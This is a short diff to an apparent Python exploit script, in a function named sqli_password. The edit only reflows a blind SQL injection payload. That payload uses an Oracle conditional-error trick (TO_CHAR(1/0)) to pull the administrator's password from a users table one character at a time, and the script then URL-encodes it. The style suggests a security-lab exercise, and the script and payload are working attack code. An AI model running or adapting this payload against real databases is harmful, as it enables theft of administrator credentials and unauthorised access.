@@ -16,8 +16,7 @@ def sqli_password(url):
             char = chr(j)
 
             sqli_payload =("' AND (SELECT CASE WHEN SUBSTR(password, %s, 1)='%s'" \
-            " THEN TO_CHAR(1/0) ELSE 'a' END FROM users" 
-            " where username='administrator') ='a--") % (i, char)
+            " THEN TO_CHAR(1/0) ELSE 'a' END FROM users where username='administrator') ='a--") % (i, char)
 
 
             sqli_payload_encoded =quote(sqli_payload)
